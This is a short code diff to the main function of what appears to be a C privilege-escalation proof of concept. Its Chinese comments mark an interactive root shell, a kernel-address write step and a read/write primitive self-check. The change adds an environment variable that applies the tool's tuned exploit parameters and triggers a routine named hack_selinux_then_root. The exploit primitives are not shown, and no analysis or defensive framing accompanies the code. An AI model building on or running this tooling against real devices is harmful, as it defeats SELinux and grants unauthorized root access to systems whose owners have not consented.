@@ -20,7 +20,7 @@ int main(int argc, char **argv) {
     if (argc > 1 && !strcmp(argv[1], "--client")) return xyao_client_main(argc, argv);
     if (argc > 1 && !strcmp(argv[1], "--verify")) return xyao_verify_main();
     // XYAO POC 模式：把已验证的一整套运行参数设为默认（不覆盖用户已设的 env）
-    if (getenv("XYAO_POC_CHECK") || getenv("XYAO_POC_SHELL")) {
+    if (getenv("XYAO_POC_CHECK") || getenv("XYAO_POC_SHELL") || getenv("XYAO_ROOT_MGR")) {
         setenv("FAST_WAKE_LOG", "1", 0);
         setenv("SHIFT_ALL", "80000", 0);
         setenv("DELTA", "0", 0);
@@ -70,7 +70,7 @@ int main(int argc, char **argv) {
         print("写入目标地址完成");
     }
     //交互式root shell
-    else if (getenv("ROOTSHELL") || getenv("XYAO_POC_CHECK") || getenv("XYAO_POC_SHELL")) hack_selinux_then_root();
+    else if (getenv("ROOTSHELL") || getenv("XYAO_POC_CHECK") || getenv("XYAO_POC_SHELL") || getenv("XYAO_ROOT_MGR")) hack_selinux_then_root();
     //读写原语自校验
     else selfCheck();
 }
